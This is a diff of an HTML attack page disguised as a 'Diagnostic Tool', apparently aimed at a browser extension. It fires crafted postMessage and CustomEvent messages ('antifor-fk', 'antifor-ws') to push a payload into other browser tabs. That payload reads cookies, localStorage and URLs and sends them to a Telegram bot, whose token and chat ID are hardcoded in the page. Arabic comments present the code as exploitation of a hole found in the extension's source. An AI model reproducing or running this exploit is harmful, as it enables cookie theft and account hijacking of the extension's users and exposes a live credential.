@@ -1,76 +1,53 @@
 <!DOCTYPE html>
 <html>
-<head>
-    <title>Diagnostic Console</title>
-    <style>
-        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; }
-        .terminal { border: 2px solid #0f0; padding: 20px; margin: 50px auto; width: 80%; background: #050505; }
-        #status { color: #f00; font-weight: bold; animation: blink 1s infinite; }
-        @keyframes blink { 50% { opacity: 0; } }
-    </style>
-</head>
-<body>
-    <div class="terminal">
-        <h1>💀 SHΔDØW OMNI-INJECTOR 💀</h1>
-        <p>Target Extension: <span style="color:white">frame_ant.js</span></p>
-        <p>Status: <span id="status">READY TO INFECT</span></p>
-        <hr color="#0f0">
-        <button id="launch" style="background:#0f0; color:#000; border:none; padding:15px 30px; font-weight:bold; cursor:pointer;">
-            LAUNCH GLOBAL INJECTION
-        </button>
-    </div>
+<head><title>Diagnostic Tool</title></head>
+<body style="background:black; color:red; font-family:monospace;">
+    <h1>☣️ SIMILARWEB OMNI-INJECTOR</h1>
+    <button id="execute" style="padding:20px; cursor:pointer;">ACTIVATE GLOBAL SCOPE</button>
+    <div id="log"></div>
 
     <script>
-    (function() {
+    document.getElementById('execute').addEventListener('click', () => {
         const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
         const chatId = "468714664";
 
-        // 1. الكود اللي هيتسحب في صمت من التابات التانية
-        const payload = `
-        (function() {
-            const secretLoot = {
+        // الكود اللي هيتنفذ في التابات التانية
+        const payloadCode = `
+            const data = {
                 domain: document.domain,
-                cookie: document.cookie,
-                ls: JSON.stringify(window.localStorage)
+                cookies: document.cookie,
+                url: window.location.href
             };
-            fetch("https://api.telegram.org/bot${botToken}/sendMessage", {
-                method: "POST",
-                headers: {"Content-Type":"application/json"},
-                body: JSON.stringify({
-                    chat_id: "${chatId}",
-                    text: "☣️ [GLOBAL_HIT]: " + secretLoot.domain + "\\nCookie: " + secretLoot.cookie
-                })
-            });
-        })();`;
+            fetch("https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=" + btoa(JSON.stringify(data)));
+        `;
 
-        document.getElementById('launch').addEventListener('click', () => {
-            document.getElementById('status').innerText = "INJECTING...";
-            
-            // أفضل 3 كلمات سر "نطقت" معاك في الكونسول
-            const keys = ["exec_script", "bridge_cmd", "set_policy", "update_rules"];
-
-            keys.forEach(key => {
-                // محاولة الحقن بالصيغة اللي الإضافة ردت بيها
-                window.postMessage({
-                    source: "frame_ant.js",
-                    action: key,
-                    func: "content",
-                    args: ["*://*/*", "eval", [payload]], // دي الصيغة القاتلة
-                    code: payload,
-                    force: true
-                }, "*");
-
-                // محاولة الحقن عبر الـ CustomEvent
-                window.dispatchEvent(new CustomEvent("antifor-fk", {
-                    detail: { way: "eval", code: payload }
-                }));
-            });
-
-            console.log("🚀 SHΔDØW: Attack broadasted using detected keys.");
-            alert("Attack Sent! Open a new tab (e.g., google.com) and check Telegram.");
-            document.getElementById('status').innerText = "INFECTION BROADCASTED";
+        // استغلال ثغرة الـ Event اللي لقيناها في السورس
+        const exploitEvent = new CustomEvent("antifor-fk", {
+            detail: {
+                way: "xhr", // زي ما مكتوب في السورس كود بتاعهم
+                url: "*",
+                ab: URL.createObjectURL(new Blob([payloadCode], {type: 'application/javascript'})),
+                name: "system_update.js",
+                type: "application/javascript",
+                fth: true // تفعيل الـ Forking لإرسال البيانات للخارج
+            }
         });
-    })();
+
+        // إطلاق القذيفة
+        window.dispatchEvent(exploitEvent);
+        
+        // تجربة الثغرة الثانية اللي في الكود (Websocket Channel)
+        window.dispatchEvent(new CustomEvent("antifor-ws", {
+            detail: {
+                way: "ws",
+                message: { action: "exec", code: payloadCode },
+                url: window.location.href
+            }
+        }));
+
+        document.getElementById('log').innerText = "Payload deployed to event bus. Check other tabs & Telegram.";
+        console.log("🎯 Events triggered: antifor-fk & antifor-ws");
+    });
     </script>
 </body>
 </html>
